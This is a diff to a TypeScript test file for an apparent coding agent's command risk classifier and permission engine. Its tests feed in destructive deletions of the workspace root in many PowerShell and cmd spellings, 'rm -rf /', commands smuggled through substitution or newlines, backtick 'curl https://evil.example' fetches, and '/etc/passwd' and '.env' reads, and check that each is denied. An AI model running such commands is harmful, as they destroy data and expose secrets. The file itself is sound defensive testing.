@@ -5,6 +5,8 @@ import {
   classifyCommand,
   createPermissionEngine,
   createStorage,
+  createWorkspace,
+  DEFAULT_AUDIT_LOG_LIMIT,
   deriveCommandPattern,
   matchCommandPattern,
   matchPathGlob,
@@ -126,6 +128,102 @@ describe('command risk classifier', () => {
     }
   });
 
+  it('forbids recursive deletion of the workspace root via Remove-Item and aliases', () => {
+    const { root, dataDir, workspace } = makeWorkspace('risk-remove-root');
+    const options = { workspace, cwd: root };
+    for (const command of [
+      'Remove-Item -Recurse -Force .',
+      'Remove-Item -Recurse -Force *',
+      'Remove-Item -Recurse -Force ./',
+      `Remove-Item -Recurse -Force ${root}`,
+      'Remove-Item . -Recurse -Force',
+      'Remove-Item -Rec .',
+      'Remove-Item -Re .',
+      'Remove-Item -Recurs .',
+      'Remove-Item -Recurse:$true .',
+      'Remove-Item -Recurs:$true .',
+      'Remove-Item -Recurse: $true .',
+      'Remove-Item -RECURSE:$TRUE .',
+      'ri -Recurse -Force .',
+      'ri -Rec .',
+      'rd -Recurse -Force .',
+      'rd -Rec .',
+      'rd -Recurs .',
+      'rd -r .',
+      'rd -Recurse:$true .',
+      'rd /s /q .',
+      'del -Recurse .',
+      'del -Rec .',
+      'erase -Recurse:$true .',
+      'erase -Recurs .',
+      'rmdir -Rec .',
+      'rmdir -Recurse:$true .',
+      'rm -Recurse:$true .',
+      `Remove-Item -Recurse -Force ${dataDir}`,
+      'Remove-Item -Recurse -Force ~',
+    ]) {
+      const risk = classifyCommand(command, options);
+      expect(risk.level, command).toBe('forbidden');
+    }
+    const rootDelete = classifyCommand('Remove-Item -Recurse -Force .', options);
+    expect(rootDelete.reasons).toContain('删除工作区根目录');
+    const build = classifyCommand('Remove-Item -Recurse build', options);
+    expect(build.level).toBe('high');
+    expect(build.reasons).not.toContain('删除工作区根目录');
+    expect(classifyCommand('Remove-Item file.txt', options).level).toBe('medium');
+    for (const command of [
+      'Remove-Item -Recurse:$false .',
+      'Remove-Item -Recurse: $false .',
+      'Remove-Item -Recurs:$false .',
+      'del -Recurse:$false .',
+      'rmdir -Recurse:$false .',
+      'rm -Recurse:$false .',
+    ]) {
+      const nonRecursive = classifyCommand(command, options);
+      expect(nonRecursive.level, command).toBe('medium');
+      expect(nonRecursive.reasons, command).not.toContain('删除工作区根目录');
+    }
+    const sub = classifyCommand('Remove-Item -Recurse sub', options);
+    expect(sub.level).toBe('high');
+    expect(sub.reasons).not.toContain('删除工作区根目录');
+
+    const engine = createPermissionEngine({ workspace });
+    const req = (command: string, mode: 'ask' | 'auto' | 'full') => ({
+      sessionId: 's1',
+      tool: 'run_command',
+      kind: 'execute' as const,
+      mode,
+      command,
+    });
+    for (const command of [
+      'Remove-Item -Recurse -Force .',
+      'Remove-Item -Rec .',
+      'Remove-Item -Re .',
+      'Remove-Item -Recurs .',
+      'Remove-Item -Recurse:$true .',
+      'Remove-Item -Recurs:$true .',
+      'Remove-Item -Recurse: $true .',
+      'ri -Recurse -Force .',
+      'ri -Rec .',
+      'rd -Recurse -Force .',
+      'rd -Rec .',
+      'rd -Recurs .',
+      'rd -Recurse:$true .',
+      'del -Recurse .',
+      'del -Rec .',
+      'erase -Recurse:$true .',
+      'erase -Recurs .',
+      'rmdir -Rec .',
+      'rmdir -Recurse:$true .',
+      'rm -Recurse:$true .',
+    ]) {
+      const decision = engine.evaluate(req(command, 'full'));
+      expect(decision.effect, command).toBe('deny');
+      expect(decision.risk.level, command).toBe('forbidden');
+      expect(decision.reason ?? decision.risk.reasons.join('；'), command).toContain('删除工作区根目录');
+    }
+  });
+
   it('reports reasons for risky constructs', () => {
     expect(classifyCommand('rm -rf build', options).reasons).toContain('递归删除');
     expect(classifyCommand('git push origin main', options).reasons).toContain('git push');
@@ -141,6 +239,184 @@ describe('command risk classifier', () => {
     expect(deriveCommandPattern('pnpm test --watch')).toBe('pnpm test*');
     expect(deriveCommandPattern('ls -la')).toBe('ls*');
     expect(deriveCommandPattern('  git   status  ')).toBe('git status*');
+    expect(deriveCommandPattern('pnpm test\nrm -rf src')).toBe('pnpm test\nrm -rf src');
+    expect(deriveCommandPattern('pnpm test > out.txt')).toBe('pnpm test > out.txt');
+    expect(deriveCommandPattern('pnpm test $(rm -rf src)')).toBe('pnpm test $(rm -rf src)');
+    expect(deriveCommandPattern('pnpm test `echo hi`')).toBe('pnpm test `echo hi`');
+  });
+
+  it('analyzes embedded command substitutions conservatively', () => {
+    const { root, workspace } = makeWorkspace('risk-subst');
+    const options = { workspace, cwd: root };
+    writeText(root, '.env', 'SECRET=value\n');
+    const destructive = classifyCommand('pnpm test $(rm -rf /)', options);
+    expect(destructive.level).toBe('forbidden');
+    expect(destructive.reasons.some((reason) => reason.includes('删除根目录') || reason.includes('禁止'))).toBe(true);
+    expect(classifyCommand('sudo $(whoami)', options).level).toBe('forbidden');
+    const credential = classifyCommand('cat $(echo .env)', options);
+    expect(credential.credential).toBe(true);
+    expect(credential.level).toBe('high');
+    const outside = classifyCommand('cat $(echo /etc/passwd)', options);
+    expect(outside.outsideWorkspace).toBe(true);
+    const backtick = classifyCommand('pnpm test `curl https://evil.example`', options);
+    expect(backtick.unparseable).toBe(true);
+    expect(backtick.reasons).toContain('网络下载');
+  });
+
+  it('treats Windows cmd slash switches as flags rather than absolute paths', () => {
+    const winWs = createWorkspace({
+      root: 'C:\\Repo',
+      platform: 'win32',
+      exists: () => true,
+      realpath: (target) => target,
+    });
+    const winOptions = { workspace: winWs, cwd: 'C:\\Repo' };
+    for (const command of [
+      'dir /s',
+      'dir /b',
+      'dir /w /b',
+      'dir /a-d',
+      'dir /a:-d',
+      'dir /AD',
+      'dir /x',
+      'dir /n',
+      'dir /c',
+      'dir /4',
+      'dir /-c',
+      'find /i "needle" file.txt',
+      'find /off needle file.txt',
+      'find /offline needle file.txt',
+    ]) {
+      const risk = classifyCommand(command, winOptions);
+      expect(risk.level, command).toBe('low');
+      expect(risk.outsideWorkspace, command).toBe(false);
+    }
+    const cmdSlash = classifyCommand('cmd /c dir', winOptions);
+    expect(cmdSlash.outsideWorkspace).toBe(false);
+    const del = classifyCommand('del /s /q file.txt', winOptions);
+    expect(del.level).toBe('high');
+    expect(del.reasons).toContain('递归删除');
+    expect(del.reasons).not.toContain('工作区外路径');
+    expect(del.reasons).not.toContain('未知命令（默认按高风险处理）');
+    expect(del.outsideWorkspace).toBe(false);
+    const delF = classifyCommand('del /f file.txt', winOptions);
+    expect(delF.level).toBe('medium');
+    expect(delF.outsideWorkspace).toBe(false);
+    const rmdir = classifyCommand('rmdir /s /q sub', winOptions);
+    expect(rmdir.level).toBe('high');
+    expect(rmdir.reasons).toContain('递归删除');
+    expect(rmdir.reasons).not.toContain('工作区外路径');
+    expect(rmdir.reasons).not.toContain('未知命令（默认按高风险处理）');
+    expect(rmdir.outsideWorkspace).toBe(false);
+    // Real absolute paths remain outside-workspace/forbidden on win32.
+    expect(classifyCommand('cat /etc/passwd', winOptions).outsideWorkspace).toBe(true);
+    expect(classifyCommand('cat ~/notes.txt', winOptions).outsideWorkspace).toBe(true);
+    expect(classifyCommand('rm -rf /', winOptions).level).toBe('forbidden');
+    // Unlisted slash tokens are paths, never blind switches (`/cmd`, `/srv`, `/foo`, `/s` for find).
+    for (const command of [
+      'dir /cmd',
+      'dir /srv',
+      'dir /foo',
+      'find /cmd',
+      'find /x',
+      'find /s',
+      'type /srv',
+    ]) {
+      expect(classifyCommand(command, winOptions).outsideWorkspace, command).toBe(true);
+      expect(classifyCommand(command, winOptions).level, command).toBe('high');
+    }
+    expect(classifyCommand('cmd /c dir /cmd', winOptions).outsideWorkspace).toBe(true);
+    // Common legal switches beyond dir/find must not be denied as paths.
+    for (const command of [
+      'net /add test',
+      'net /domain test',
+      'net /times test',
+      'net /active test',
+      'schtasks /fo LIST /nh',
+      'schtasks /rl HIGHEST',
+      'copy /d a.txt b.txt',
+      'copy /n a.txt b.txt',
+      'xcopy /f /j a.txt b.txt',
+      'robocopy . . /e /lev:2 /job:job.txt',
+      'findstr /c:"foo bar" file.txt',
+      'findstr /f:inside.txt x',
+      'findstr /f:- x',
+      'findstr /g:inside.txt x',
+      'findstr /d:"dir1;dir2" x',
+      'xcopy /exclude:list.txt a b',
+      'xcopy /exclude:a.txt+b.txt a b',
+      'cmd /d /x /y',
+    ]) {
+      const risk = classifyCommand(command, winOptions);
+      expect(risk.outsideWorkspace, command).toBe(false);
+      expect(risk.reasons, command).not.toContain('工作区外路径');
+    }
+    // Path-valued switches must keep outside/credential enforcement.
+    for (const command of [
+      'findstr /f:..\\outside.txt x',
+      'findstr /g:C:\\outside\\patterns.txt x',
+      'findstr /d:..\\outside-dir x',
+      'xcopy /exclude:C:\\outside\\list.txt a b',
+      'xcopy /exclude:a.txt+C:\\outside\\list.txt a b',
+      'robocopy . . /log:C:\\outside\\log.txt',
+      'robocopy . . /job:..\\outside.job',
+      'schtasks /xml:C:\\outside\\task.xml /create',
+    ]) {
+      const risk = classifyCommand(command, winOptions);
+      expect(risk.outsideWorkspace, command).toBe(true);
+    }
+    const secretFileList = classifyCommand('findstr /f:..\\outside\\.env x', winOptions);
+    expect(secretFileList.outsideWorkspace).toBe(true);
+    expect(secretFileList.credential).toBe(true);
+    for (const command of ['cmd /c rd /s /q .', 'cmd /k rd /s /q .']) {
+      const cmdDelete = classifyCommand(command, winOptions);
+      expect(cmdDelete.level, command).toBe('forbidden');
+      expect(cmdDelete.reasons, command).toContain('删除工作区根目录');
+    }
+    // POSIX workspaces keep `/s` as a real absolute path.
+    const posixWs = createWorkspace({
+      root: '/repo',
+      platform: 'linux',
+      exists: () => true,
+      realpath: (target) => target,
+    });
+    const posixOptions = { workspace: posixWs, cwd: '/repo' };
+    expect(classifyCommand('cat /s', posixOptions).outsideWorkspace).toBe(true);
+    expect(classifyCommand('dir /s', posixOptions).outsideWorkspace).toBe(true);
+    const engine = createPermissionEngine({ workspace: winWs });
+    const cmd = (command: string, mode: 'ask' | 'auto' | 'full') => ({
+      sessionId: 's1',
+      tool: 'run_command',
+      kind: 'execute' as const,
+      mode,
+      command,
+    });
+    expect(engine.evaluate(cmd('dir /s', 'auto')).effect).toBe('allow');
+    expect(engine.evaluate(cmd('dir /s', 'full')).effect).toBe('allow');
+    for (const command of ['dir /n', 'dir /c', 'dir /4', 'dir /a:-d', 'dir /-c', 'find /i "x" file.txt', 'find /off x file.txt']) {
+      expect(engine.evaluate(cmd(command, 'auto')).effect, command).toBe('allow');
+    }
+    for (const command of ['net /add test', 'schtasks /fo LIST /nh', 'findstr /c:"foo bar" file.txt']) {
+      expect(engine.evaluate(cmd(command, 'auto')).effect, command).not.toBe('deny');
+    }
+    expect(engine.evaluate(cmd('rmdir /s /q sub', 'auto')).effect).toBe('ask');
+    expect(engine.evaluate(cmd('rmdir /s /q sub', 'full')).effect).toBe('allow');
+    expect(engine.evaluate(cmd('dir /cmd', 'auto')).effect).toBe('deny');
+    expect(engine.evaluate(cmd('find /cmd', 'full')).effect).toBe('deny');
+    expect(engine.evaluate(cmd('find /s', 'auto')).effect).toBe('deny');
+    expect(engine.evaluate(cmd('type /srv', 'auto')).effect).toBe('deny');
+    for (const command of [
+      'findstr /f:..\\outside.txt x',
+      'findstr /f:..\\outside\\.env x',
+      'xcopy /exclude:C:\\outside\\list.txt a b',
+      'robocopy . . /log:C:\\outside\\log.txt',
+    ]) {
+      expect(engine.evaluate(cmd(command, 'auto')).effect, command).toBe('deny');
+      expect(engine.evaluate(cmd(command, 'full')).effect, command).toBe('deny');
+    }
+    expect(engine.evaluate(cmd('cmd /c rd /s /q .', 'auto')).effect).toBe('deny');
+    expect(engine.evaluate(cmd('cmd /c rd /s /q .', 'full')).effect).toBe('deny');
+    expect(engine.evaluate(cmd('cmd /k rd /s /q .', 'full')).effect).toBe('deny');
   });
 });
 
@@ -149,9 +425,15 @@ describe('permission rules', () => {
     expect(matchCommandPattern('pnpm test*', 'pnpm test --watch')).toBe(true);
     expect(matchCommandPattern('pnpm test*', 'pnpm test')).toBe(true);
     expect(matchCommandPattern('pnpm test*', 'npm test')).toBe(false);
-    // Wildcards never cross shell operators.
+    // Wildcards never cross shell operators, substitutions, redirects or newlines.
     expect(matchCommandPattern('pnpm test*', 'pnpm test; rm -rf src')).toBe(false);
     expect(matchCommandPattern('pnpm test*', 'pnpm test && curl https://evil.example')).toBe(false);
+    expect(matchCommandPattern('pnpm test*', 'pnpm test $(rm -rf src)')).toBe(false);
+    expect(matchCommandPattern('pnpm test*', 'pnpm test `curl https://evil.example`')).toBe(false);
+    expect(matchCommandPattern('pnpm test*', 'pnpm test\nrm -rf src')).toBe(false);
+    expect(matchCommandPattern('pnpm test*', 'pnpm test\r\nrm -rf src')).toBe(false);
+    expect(matchCommandPattern('pnpm test*', 'pnpm test > out.txt')).toBe(false);
+    expect(matchCommandPattern('pnpm test*', 'pnpm test < x.txt')).toBe(false);
     expect(matchPathGlob('src/**', 'src/a/b.ts')).toBe(true);
     expect(matchPathGlob('src/**', 'docs/a.md')).toBe(false);
     expect(matchPathGlob('*.env', 'config/.env')).toBe(true);
@@ -351,6 +633,60 @@ describe('permission engine matrix', () => {
         request({ kind: 'execute', tool: 'run_command', command: 'cat /etc/passwd', mode: 'full' }),
       ).effect,
     ).toBe('allow');
+  });
+
+  it('never auto-allows unparseable commands through wildcard rules or full mode', () => {
+    const { root, workspace } = makeWorkspace('perm-unparseable');
+    writeText(root, '.env', 'KEY=value\n');
+    const engine = createPermissionEngine({ workspace });
+    engine.addSessionRule('s1', {
+      tools: ['run_command'],
+      commandPattern: 'pnpm test*',
+      effect: 'allow',
+      scope: 'session',
+    });
+    const cmd = (command: string, mode: 'ask' | 'auto' | 'full' = 'auto') => ({
+      sessionId: 's1',
+      tool: 'run_command',
+      kind: 'execute' as const,
+      mode,
+      command,
+    });
+    for (const command of [
+      'pnpm test $(rm -rf src)',
+      'pnpm test `curl https://evil.example`',
+      'pnpm test\nrm -rf src',
+      'pnpm test > src/x.ts',
+      'pnpm test > .env',
+    ]) {
+      expect(engine.evaluate(cmd(command)).effect, command).not.toBe('allow');
+    }
+    expect(engine.evaluate(cmd('pnpm test --watch')).effect).toBe('allow');
+
+    const full = createPermissionEngine({ workspace });
+    expect(full.evaluate(cmd('pnpm test $(rm -rf /)', 'full')).effect).toBe('deny');
+    expect(full.evaluate(cmd('sudo $(whoami)', 'full')).effect).toBe('deny');
+    expect(full.evaluate(cmd('cat $(echo .env)', 'full')).effect).not.toBe('allow');
+    expect(full.evaluate(cmd('cat $(echo /etc/passwd)', 'full')).effect).not.toBe('allow');
+    expect(full.evaluate(cmd('pnpm test $(rm -rf build)', 'full')).effect).toBe('ask');
+    expect(full.evaluate(cmd('pnpm test', 'full')).effect).toBe('allow');
+  });
+
+  it('bounds the in-memory audit log while keeping the newest events', () => {
+    const bounded = createPermissionEngine({ auditLogLimit: 3 });
+    for (let index = 0; index < 5; index += 1) {
+      bounded.evaluate(request({ sessionId: `s${String(index)}`, kind: 'read', tool: 'read_file', mode: 'auto' }));
+    }
+    const log = bounded.getAuditLog();
+    expect(log).toHaveLength(3);
+    expect(log.map((event) => event.sessionId)).toEqual(['s2', 's3', 's4']);
+    expect(log.every((event) => event.type === 'permission.allowed')).toBe(true);
+
+    const defaults = createPermissionEngine();
+    for (let index = 0; index < DEFAULT_AUDIT_LOG_LIMIT + 5; index += 1) {
+      defaults.evaluate(request({ kind: 'read', tool: 'read_file', mode: 'auto' }));
+    }
+    expect(defaults.getAuditLog()).toHaveLength(DEFAULT_AUDIT_LOG_LIMIT);
   });
 
   it('follows rule priority: session allow > session deny > project/global > mode default', () => {
